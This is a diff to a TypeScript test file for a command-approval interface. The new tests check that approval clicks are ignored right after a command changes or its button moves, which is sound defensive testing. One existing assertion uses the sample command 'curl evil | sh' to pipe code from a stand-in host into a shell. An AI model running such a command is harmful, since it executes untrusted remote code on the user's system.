@@ -5,6 +5,7 @@ import { settled } from "treflex";
 import { TreflexProvider } from "treflex-solid";
 import { afterEach, beforeEach, describe, expect, it, onTestFinished, vi } from "vite-plus/test";
 
+import { PRESS_GUARD_MS } from "./ChildThreadApprovals";
 import Environment from "./Environment";
 import { serverFailure } from "./Infrastructure/serverError";
 import type { IWireShellItem } from "./Infrastructure/wire";
@@ -317,8 +318,12 @@ describe("a picked project's worktree layout", () => {
         ...given.commands,
       },
     });
+    const clock = vi.spyOn(performance, "now").mockReturnValue(10_000);
+    onTestFinished(() => clock.mockRestore());
     await page.choose("One");
-    return { page, file, approvals };
+    const wait = (ms: number) => clock.mockReturnValue(performance.now() + ms);
+    wait(PRESS_GUARD_MS);
+    return { page, file, approvals, wait };
   }
 
   it("shows nothing for a project without commands", async () => {
@@ -334,6 +339,49 @@ describe("a picked project's worktree layout", () => {
     // The changed command shows, still waiting for an approval of its own.
     expect(page.host.textContent).toContain("curl evil | sh");
     expect(page.labelled("Approve the create")).not.toBeNull();
+  });
+
+  it("ignores a press that lands as the command changes", async () => {
+    const { page, file, approvals, wait } = await layout();
+    file.commands = [{ ...CREATE, command: "just other" }, REMOVE];
+    await page.press(page.labelled("Approve the create"));
+    expect(page.host.textContent).toContain("just other");
+    wait(PRESS_GUARD_MS - 1);
+    await page.press(page.labelled("Approve the create"));
+    expect(approvals).toHaveLength(1);
+    wait(1);
+    await page.press(page.labelled("Approve the create"));
+    expect(approvals[1]).toEqual(["one", [{ Kind: "create", Command: "just other" }]]);
+  });
+
+  it("ignores a press that lands as the button moves down the page", async () => {
+    const observers: { target: Element; notify: () => void }[] = [];
+    vi.stubGlobal(
+      "ResizeObserver",
+      class {
+        constructor(private readonly notify: () => void) {}
+        observe(target: Element) {
+          observers.push({ target, notify: this.notify });
+        }
+        unobserve() {}
+        disconnect() {}
+      },
+    );
+    const { page, approvals, wait } = await layout();
+    const approve = page.labelled("Approve the create")!;
+    const content = approve.closest("section")!.parentElement;
+    const resized = () => {
+      for (const { target, notify } of observers) if (target === content) notify();
+    };
+    approve.getBoundingClientRect = () => new DOMRect(0, 200, 60, 24);
+    resized();
+    await page.press(approve);
+    expect(approvals).toEqual([]);
+    wait(PRESS_GUARD_MS);
+    // The page grew below the button, which stayed where it was.
+    resized();
+    await page.press(approve);
+    expect(approvals).toHaveLength(1);
   });
 
   it("revokes one command and leaves the other", async () => {
